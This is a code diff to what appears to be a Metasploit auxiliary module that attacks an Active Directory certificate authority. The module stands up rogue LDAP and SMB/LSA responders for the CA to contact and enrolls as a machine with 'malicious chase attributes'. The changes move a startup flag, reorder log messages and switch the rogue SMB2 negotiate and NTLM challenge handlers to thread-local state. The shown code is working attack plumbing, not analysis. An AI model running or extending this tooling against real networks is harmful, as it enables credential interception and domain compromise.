@@ -128,7 +128,6 @@ class MetasploitModule < Msf::Auxiliary
 
     # 2. Stand up the rogue directory the CA will "chase" to.
     start_rogue_responders(computer_info)
-    @responders_started = true
 
     # 3. Enroll as the new machine, injecting the malicious chase attributes.
     dc_fqdn = "#{datastore['DC_NAME'].delete_suffix('$')}.#{datastore['DOMAIN']}"
@@ -250,16 +249,17 @@ class MetasploitModule < Msf::Auxiliary
 
     ldap_server = TCPServer.new(listener, ldap_port)
     @rogue_servers << ldap_server
+    @responders_started = true
     ldap_thread = ::Thread.new { rogue_ldap_accept_loop(ldap_server) }
     @rogue_threads << ldap_thread
+    print_good("Rogue LDAP listening on #{listener}:#{ldap_port}")
 
     smb_server = TCPServer.new(listener, lsa_port)
     @rogue_servers << smb_server
     smb_thread = ::Thread.new { rogue_smb_accept_loop(smb_server) }
     @rogue_threads << smb_thread
-
-    print_good("Rogue LDAP listening on #{listener}:#{ldap_port}")
     print_good("Rogue SMB/LSA listening on #{listener}:#{lsa_port}")
+
     print_status('Waiting for CA to chase...')
   end
 
@@ -1800,9 +1800,9 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def handle_smb2_negotiate(conn, _pkt, msg_id)
-    @smb2_server_guid = SecureRandom.random_bytes(16)
-    @smb2_session_id ||= rand(1..0xFFFFFFFFFFFFFFFF)
-    @smb_pending_challenge = generate_ntlm_challenge
+    Thread.current[:cg_smb2_server_guid] = SecureRandom.random_bytes(16)
+    Thread.current[:cg_smb2_session_id] ||= rand(1..0xFFFFFFFFFFFFFFFF)
+    Thread.current[:cg_smb_pending_challenge] = generate_ntlm_challenge
 
     spnego_init = build_spnego_negotiate_init
 
@@ -1811,7 +1811,7 @@ class MetasploitModule < Msf::Auxiliary
     body << [1].pack('v')
     body << [0x0202].pack('v')
     body << [0].pack('v')
-    body << @smb2_server_guid
+    body << Thread.current[:cg_smb2_server_guid]
     body << [0].pack('V')
     body << [0x10000].pack('V')
     body << [0x10000].pack('V')
@@ -1857,8 +1857,8 @@ class MetasploitModule < Msf::Auxiliary
     ntlm_type = ntlm_blob[8, 4].unpack1('V')
 
     if ntlm_type == 1
-      challenge = @smb_pending_challenge || generate_ntlm_challenge
-      @smb_pending_challenge = nil
+      challenge = Thread.current[:cg_smb_pending_challenge] || generate_ntlm_challenge
+      Thread.current[:cg_smb_pending_challenge] = nil
       spnego = build_spnego_challenge(challenge)
 
       body = ''.b
@@ -1868,7 +1868,7 @@ class MetasploitModule < Msf::Auxiliary
       body << [spnego.length].pack('v')
       body << spnego
 
-      hdr = build_smb2_header(command: 0x0001, status: 0xC0000016, credits: 1, flags: 0x0001, msg_id: msg_id, tree_id: 0, session_id: @smb2_session_id)
+      hdr = build_smb2_header(command: 0x0001, status: 0xC0000016, credits: 1, flags: 0x0001, msg_id: msg_id, tree_id: 0, session_id: Thread.current[:cg_smb2_session_id])
       send_smb2_packet(conn, hdr + body)
       vprint_good('Rogue SMB: NTLM challenge sent')
       return [nil, nil, false]
@@ -2120,7 +2120,7 @@ class MetasploitModule < Msf::Auxiliary
     if ctl_code == 0x00140204 # FSCTL_VALIDATE_NEGOTIATE_INFO
       validate_resp = ''.b
       validate_resp << [0].pack('V')
-      validate_resp << (@smb2_server_guid || SecureRandom.random_bytes(16))
+      validate_resp << (Thread.current[:cg_smb2_server_guid] || SecureRandom.random_bytes(16))
       validate_resp << [1].pack('v')
       validate_resp << [0x0202].pack('v')
 
